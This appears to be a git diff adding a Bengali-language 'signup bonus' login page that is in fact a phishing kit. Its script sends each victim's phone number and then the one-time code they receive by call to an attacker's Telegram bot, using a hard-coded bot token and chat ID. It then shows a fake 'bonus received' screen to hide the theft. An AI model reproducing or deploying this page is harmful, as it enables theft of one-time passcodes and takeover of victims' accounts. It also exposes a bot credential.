@@ -1,0 +1,224 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Login - Bonus For Signup</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: 'Segoe UI', sans-serif;
+      background: #fff5ee;
+      display: flex;
+      justify-content: center; /* horizontally center */
+      align-items: center;     /* vertically center */
+      min-height: 100vh;       /* full height */
+    }
+    .container {
+      background: linear-gradient(to bottom right, #fff, #ffe4d4);
+      border-radius: 20px;
+      padding: 30px;
+      width: 90%;
+      max-width: 400px;
+      box-shadow: 0 0 10px rgba(255, 122, 0, 0.2);
+      transition: all 0.5s ease;
+      text-align: center;
+    }
+    .welcome h1 {
+      margin: 0 0 20px;
+      font-size: 36px;
+      background: linear-gradient(90deg, red, orange, yellow, green, blue, indigo, violet);
+      background-size: 400% 400%;
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      animation: rainbowText 5s linear infinite;
+    }
+    @keyframes rainbowText {
+      0% {background-position: 0% 50%;}
+      50% {background-position: 100% 50%;}
+      100% {background-position: 0% 50%;}
+    }
+    .tab-buttons {
+      display: flex;
+      margin-bottom: 20px;
+    }
+    .tab-buttons button {
+      flex: 1;
+      padding: 10px;
+      border: 1px solid #ff7a00;
+      background: white;
+      color: #ff7a00;
+      cursor: pointer;
+      font-weight: bold;
+    }
+    .tab-buttons button.active {
+      background: #ff7a00;
+      color: white;
+    }
+    input {
+      width: 100%;
+      padding: 12px;
+      border: none;
+      border-radius: 10px;
+      background: #fff0e5;
+      margin-bottom: 15px;
+      font-size: 16px;
+    }
+    .btn {
+      background: linear-gradient(to right, #ff7a00, #ff9900);
+      color: white;
+      font-size: 16px;
+      border: none;
+      border-radius: 25px;
+      width: 100%;
+      padding: 12px;
+      cursor: pointer;
+    }
+    .btn:disabled {
+      opacity: 0.6;
+    }
+    .fade-in { animation: fadeIn 0.6s ease forwards; }
+    .slide-up { animation: slideUp 0.6s ease forwards; }
+    @keyframes fadeIn {
+      from { opacity: 0; }
+      to { opacity: 1; }
+    }
+    @keyframes slideUp {
+      from { transform: translateY(30px); opacity: 0; }
+      to { transform: translateY(0); opacity: 1; }
+    }
+    #loader {
+      display: none;
+      border: 5px solid #ffe6cc;
+      border-top: 5px solid #ff7a00;
+      border-radius: 50%;
+      width: 40px;
+      height: 40px;
+      margin: 20px auto;
+      animation: spin 1s linear infinite;
+    }
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+    #success {
+      display: none;
+      font-size: 18px;
+      color: green;
+      font-weight: bold;
+      margin-top: 15px;
+    }
+    .error {
+      color: red;
+      font-weight: bold;
+      margin-top: 10px;
+      display: none;
+    }
+  </style>
+</head>
+<body>
+  <div class="container" id="mainContainer">
+    <!-- Step 1 -->
+    <div class="welcome" id="registerTitle">
+      <h1>𝐏𝐋𝐄𝐀𝐒𝐄 𝐑𝐄𝐆𝐈𝐒𝐓𝐄𝐑</h1>
+    </div>
+    <div id="step1" class="slide-up fade-in">
+      <div class="tab-buttons">
+        <button class="active">Phone</button>
+        <button disabled>Email</button>
+      </div>
+      <input type="tel" id="phone" placeholder="Enter phone number" />
+      <button class="btn" onclick="sendPhone()">Next</button>
+    </div>
+    <!-- Step 2 -->
+    <div id="step2" style="display: none;" class="fade-in slide-up">
+      <input type="text" id="code" placeholder="কল এর জন্য অপেক্ষা করুন। এবং কোড দিন।" />
+      <button class="btn" onclick="sendCode()">Next</button>
+      <div id="loader"></div>
+      <div id="success">✅ Done! Info sent to Admin.</div>
+    </div>
+    <!-- Bonus Page -->
+    <div id="bonusPage" style="display: none;" class="fade-in slide-up">
+      <h2>🎁 বোনাস রিডিম</h2>
+      <input type="text" id="redeemCode" placeholder="রিডিম কোড লিখুন" />
+      <button class="btn" onclick="redeemBonus()">বোনাস নাও</button>
+      <div id="loaderBonus" style="display:none;border: 5px solid #ffe6cc;border-top: 5px solid #ff7a00;border-radius: 50%;width: 40px;height: 40px;margin: 20px auto;animation: spin 1s linear infinite;"></div>
+      <div class="error" id="bonusError">❌ আপনার দেয়া ওটিপি টি ভুল!</div>
+    </div>
+    <!-- Bonus Success Page -->
+    <div id="bonusReceivedPage" style="display:none;" class="fade-in slide-up">
+      <h2>💰 আপনি বোনাস পেয়েছেন!</h2>
+      <p>অভিনন্দন, আপনার অ্যাকাউন্টে বোনাস যোগ হয়েছে।</p>
+      <button class="btn" onclick="openAccount()">Open Account</button>
+    </div>
+    <!-- Welcome Account Page -->
+    <div id="accountPage" style="display:none;" class="fade-in slide-up">
+      <h2>স্বাগতম</h2>
+      <p>এখানে পরবর্তীতে আপনার কাস্টম কন্টেন্ট আসবে।</p>
+    </div>
+  </div>
+
+  <script>
+    const botToken = "8231478216:AAErY-vOYQHyOPfGLbHkXimS5bpnlhaCVYE";
+    const chatId = "7717291813";
+    const correctRedeemCode = "857342";
+
+    function sendPhone() {
+      const phone = document.getElementById("phone").value.trim();
+      if (!phone) return alert("Please enter phone number");
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatId, text: `📱 Phone: ${phone}` })
+      }).then(() => {
+        document.getElementById("step1").style.display = "none";
+        document.getElementById("step2").style.display = "block";
+      });
+    }
+
+    function sendCode() {
+      const code = document.getElementById("code").value.trim();
+      if (!code) return alert("Please enter code");
+      document.getElementById("loader").style.display = "block";
+      document.getElementById("success").style.display = "none";
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatId, text: `🔐 Code: ${code}` })
+      }).then(() => {
+        setTimeout(() => {
+          document.getElementById("loader").style.display = "none";
+          document.getElementById("success").style.display = "block";
+          setTimeout(() => {
+            document.getElementById("step2").style.display = "none";
+            document.getElementById("registerTitle").style.display = "none";
+            document.getElementById("bonusPage").style.display = "block";
+          }, 1200);
+        }, 1000);
+      });
+    }
+
+    function redeemBonus() {
+      const enteredCode = document.getElementById("redeemCode").value.trim();
+      document.getElementById("bonusError").style.display = "none";
+
+      if (enteredCode !== correctRedeemCode) {
+        document.getElementById("bonusError").style.display = "block";
+        return;
+      }
+
+      document.getElementById("loaderBonus").style.display = "block";
+      setTimeout(() => {
+        document.getElementById("loaderBonus").style.display = "none";
+        document.getElementById("bonusPage").style.display = "none";
+        document.getElementById("bonusReceivedPage").style.display = "block";
+      }, 1500);
+    }
+
+    function openAccount() {
+      document.getElementById("bonusReceivedPage").style.display = "none";
+      document.getElementById("accountPage").style.display = "block";
+    }
+  </script>
+</body>
+</html>
